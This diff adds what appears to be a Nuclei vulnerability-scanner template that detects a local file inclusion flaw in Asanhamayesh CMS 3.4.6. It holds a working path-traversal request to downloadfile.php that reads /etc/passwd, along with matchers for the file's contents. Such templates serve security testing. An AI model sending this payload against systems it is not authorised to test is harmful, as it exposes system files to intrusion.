@@ -1,0 +1,23 @@
+id: asanhamayesh-lfi
+info:
+  name: Asanhamayesh CMS 3.4.6 - Local File Inclusion
+  severity: high
+  tags:
+  - asanhamayesh
+  - lfi
+  - traversal
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/downloadfile.php?file=../../../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
